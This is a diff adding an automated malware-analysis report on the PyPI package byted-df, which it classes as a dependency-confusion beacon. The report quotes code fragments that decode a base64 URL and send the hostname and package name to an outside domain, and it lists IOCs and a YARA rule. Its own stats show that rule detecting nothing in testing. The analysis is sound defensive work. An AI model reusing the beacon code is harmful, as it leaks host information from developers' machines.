@@ -1,0 +1,199 @@
+{
+  "package": {
+    "name": "byted-df",
+    "version": "99.1.1",
+    "sha256": "2ce21b82f0c86471503ca4fb1c6a678d6ed4722fa75596ee409bd3400e0ac1ee",
+    "files_count": 8
+  },
+  "verdict": {
+    "label": "malicious",
+    "confidence": "medium"
+  },
+  "family": {
+    "name": "",
+    "behavior_type": "dependency_confusion_beacon",
+    "confidence": "medium",
+    "sources": []
+  },
+  "behaviors": [
+    {
+      "description": "Gửi thông tin máy qua mạng đến địa chỉ cố định.",
+      "evidence": {
+        "tool": "read_metadata",
+        "file": "byted_df/__init__.py",
+        "line": 18,
+        "snippet": "url = base64.b64decode(f'{u1}{u2}').decode('utf-8') + f'?h={hostname}&pkg={pkg_name}'"
+      },
+      "evidence_ids": [
+        "E1",
+        "E2",
+        "E3"
+      ]
+    },
+    {
+      "description": "Thông tin máy (hostname, user, IP) chảy vào lời gọi mạng - dấu hiệu beacon dependency confusion",
+      "evidence": {
+        "tool": "semgrep_scan",
+        "file": "byted_df/__init__.py",
+        "line": 21,
+        "snippet": "response = urllib.request.urlopen(url, context=ssl_context)"
+      },
+      "evidence_ids": [
+        "E4"
+      ]
+    },
+    {
+      "description": "Detects system info collection combined with network exfiltration (hostname/user in HTTP requests)",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "byted_df/__init__.py",
+        "line": 13,
+        "snippet": "hostname = socket.gethostname()"
+      },
+      "evidence_ids": [
+        "E7"
+      ]
+    },
+    {
+      "description": "Detects system info collection combined with network exfiltration (hostname/user in HTTP requests)",
+      "evidence": {
+        "tool": "guarddog_scan",
+        "file": "byted_df/__init__.py",
+        "line": 21,
+        "snippet": "response = urllib.request.urlopen(url, context=ssl_context)"
+      },
+      "evidence_ids": [
+        "E8"
+      ]
+    }
+  ],
+  "iocs": [
+    {
+      "type": "url",
+      "value": "https://6fdfcce6.0wn.sh",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "byted_df/__init__.py",
+        "line": 18
+      },
+      "added_by": "agent"
+    },
+    {
+      "type": "domain",
+      "value": "6fdfcce6.0wn.sh",
+      "evidence": {
+        "tool": "static_facts",
+        "file": "byted_df/__init__.py",
+        "line": 18
+      },
+      "added_by": "agent"
+    }
+  ],
+  "attack": [
+    {
+      "id": "T1195.002",
+      "name": "Supply Chain Compromise: Compromise Software Supply Chain",
+      "evidence": "read_metadata: gói PyPI byted-df==99.1.1 phát tán mã độc qua kho gói",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1082",
+      "name": "System Information Discovery",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại byted_df/__init__.py:21",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1041",
+      "name": "Exfiltration Over C2 Channel",
+      "evidence": "semgrep_scan: rule cmp198-host-info-exfil tại byted_df/__init__.py:21",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1027",
+      "name": "Obfuscated Files or Information",
+      "evidence": "static_facts: rule T1027 tại byted_df/__init__.py:18",
+      "added_by": "agent"
+    },
+    {
+      "id": "T1059.004",
+      "name": "Command and Scripting Interpreter: Unix Shell",
+      "evidence": "static_facts: rule T1059.004 tại byted_df/__init__.py:18",
+      "added_by": "agent"
+    }
+  ],
+  "yara_rule": "rule CMP198_PyPI_dependency_confusion_beacon\n{\n    meta:\n        description = \"Sinh tu dong tu bao cao agent CMP198 (IOC va ma co bang chung)\"\n        author = \"agent\"\n        date = \"2026-12-30\"\n        hash = \"2ce21b82f0c86471503ca4fb1c6a678d6ed4722fa75596ee409bd3400e0ac1ee\"\n        package = \"byted-df==99.1.1\"\n        behavior = \"dependency_confusion_beacon\"\n    strings:\n        $code0 = \"url = base64.b64decode(f'{u1}{u2}').decode('utf-8') + f'?h={host\" ascii\n        $near0 = \"url = base64.b64decode(f'{u1}{u2}').decode('utf-8') + f'?h={host\" ascii\n        $near1 = \"u2 = 'ZmRmY2NlNi4wd24uc2g='\" ascii\n        $near2 = \"u1 = 'aHR0cHM6Ly82'\" ascii\n        $near3 = \"response = urllib.request.urlopen(url, context=ssl_context)\" ascii\n        $near4 = \"hostname = socket.gethostname()\" ascii\n        $near5 = \"content = response.read()\" ascii\n        $near6 = \"print(content.decode('utf-8'))\" ascii\n        $near7 = \"ssl_context = ssl._create_unverified_context()\" ascii\n        $near8 = \"pkg_name = inspect.currentframe().f_globals['__name__']\" ascii\n    condition:\n        filesize < 2MB and (any of ($code*) or 7 of ($near*))\n}\n",
+  "yara_test": {
+    "tpr": 0.0,
+    "fpr": 0.0
+  },
+  "unknowns": [
+    "code nâng suspicious lên malicious vì có bằng chứng mạnh: triage high + rule Semgrep ERROR cmp198-host-info-exfil (dependency_confusion_beacon)"
+  ],
+  "stats": {
+    "steps": 3,
+    "tool_calls": 6,
+    "tool_errors": 0,
+    "format_errors": 0,
+    "final_retries": 0,
+    "unavailable_calls": 0,
+    "context_trims": 0,
+    "tools_unavailable": [],
+    "verdict_missing": false,
+    "unsupported_claims": 0,
+    "tokens": 7172,
+    "seconds": 14.35,
+    "ram_peak_mb": 425.7,
+    "ram_agent_peak_mb": 97.0,
+    "ram_source": "psutil",
+    "llm_ram_mb": 0.0,
+    "llm_vram_mb": 4541.3,
+    "attack_added": 5,
+    "read_file_capped": 0,
+    "yara_capped": 0,
+    "scan_nudges": 0,
+    "duplicate_calls": 0,
+    "final_revisions": 0,
+    "early_stop": false,
+    "forced_final": false,
+    "llm_errors": 0,
+    "degenerate_replies": 0,
+    "triage_level": "high",
+    "triage_escalations": 0,
+    "triage_blocked": 0,
+    "early_decision": "triage high + rule Semgrep ERROR cmp198-host-info-exfil (dependency_confusion_beacon)",
+    "verify_targets": 1,
+    "verify": "scanner",
+    "model_verdict": "suspicious",
+    "floor_reasons": [
+      "rule_manh"
+    ],
+    "post_tools": [
+      "fuzzy_similarity"
+    ],
+    "verdict_promoted": true,
+    "evidence_items": 16,
+    "yara_post": {
+      "status": "ok",
+      "tuned_on": "tune",
+      "tries": 2,
+      "levels": [
+        1,
+        2
+      ],
+      "level": 1,
+      "tune": {
+        "tpr": 0.0,
+        "fpr": 0.0
+      },
+      "tpr": 0.0,
+      "fpr": 0.0,
+      "tpr_other": 0.0,
+      "other_total": 4,
+      "family_filter": "dependency_confusion_beacon",
+      "meets_target": false,
+      "ms": 595
+    },
+    "package_subdir": "tmp/tmpj_xckggp/byted-df"
+  },
+  "log_file": "/home/kali/kq-chinhthuc/20261230_231702_200x3/logs/20261230_233335_849431_2024-11-29-byted-df-v99.1.1.jsonl"
+}
